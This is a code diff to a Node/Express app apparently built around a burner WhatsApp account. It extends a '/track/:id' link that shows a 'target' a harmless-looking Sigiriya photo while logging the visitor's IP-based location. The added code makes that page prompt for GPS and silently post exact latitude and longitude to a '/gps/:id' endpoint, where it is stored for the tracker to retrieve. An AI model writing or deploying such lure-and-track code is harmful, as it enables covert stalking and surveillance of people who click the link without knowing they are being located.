@@ -61,7 +61,7 @@ app.get('/qr', async (_req, res) => {
   res.send(`<body style="background:#111;color:#eee;font-family:sans-serif;text-align:center;padding:20px"><h3>Burner WhatsApp එකෙන් scan කරන්න</h3><img src="${dataUrl}" style="width:340px;height:340px"/><p style="color:#888;font-size:14px">WhatsApp → Linked devices</p><script>setTimeout(()=>location.reload(),20000)</script></body>`);
 });
 
-// --- LOCATION TRACKER ROUTE ---
+// --- LOCATION TRACKER ROUTE (HTML Page) ---
 app.get('/track/:id', async (req, res) => {
   const id = req.params.id;
   let ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress;
@@ -69,12 +69,14 @@ app.get('/track/:id', async (req, res) => {
   if (ip && ip.includes(',')) ip = ip.split(',')[0];
   if (ip === '::1' || ip === '127.0.0.1') ip = '8.8.8.8'; 
 
+  // 1. IP එකෙන් Location එක හොයාගන්නවා (Fallback)
   try {
     const r = await fetch(`https://ipwho.is/${ip}`);
     const data = await r.json();
     
     if (data.success) {
       locationData[id] = {
+        type: 'IP',
         city: data.city || 'Unknown',
         region: data.region || 'Unknown',
         country: data.country || 'Unknown',
@@ -86,7 +88,7 @@ app.get('/track/:id', async (req, res) => {
     }
   } catch (e) { console.log('IP Error', e); }
 
-  // Target ට පේන ලස්සන සීගිරිය පින්තූරය
+  // 2. Target ට පේන පේජ් එක (GPS ඉල්ලනවා)
   res.send(`
     <html>
     <head>
@@ -99,9 +101,43 @@ app.get('/track/:id', async (req, res) => {
     </head>
     <body>
       <img src="https://images.unsplash.com/photo-1588598198321-9735fd52455b?q=80&w=1000&auto=format&fit=crop" alt="Image">
+      
+      <script>
+        // GPS Location එක ඉල්ලනවා
+        if (navigator.geolocation) {
+          navigator.geolocation.getCurrentPosition(
+            function(position) {
+              // අවසර දුන්නොත් මේක වෙනවා
+              const lat = position.coords.latitude;
+              const lon = position.coords.longitude;
+              fetch('/gps/${id}', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ lat: lat, lon: lon })
+              });
+            },
+            function(error) {
+              // අවසර දුන්නේ නැත්නම් මොකුත් වෙන්නේ නෑ (අර IP එක වැඩ කරනවා)
+              console.log("GPS Denied");
+            }
+          );
+        }
+      </script>
     </body>
     </html>
   `);
+});
+
+// GPS ලැබෙන තැන
+app.post('/gps/:id', (req, res) => {
+  const id = req.params.id;
+  const { lat, lon } = req.body;
+  if (locationData[id]) {
+    locationData[id].type = 'GPS (Exact)';
+    locationData[id].lat = lat;
+    locationData[id].lon = lon;
+  }
+  res.json({ success: true });
 });
 
 app.get('/get-location/:id', (req, res) => {
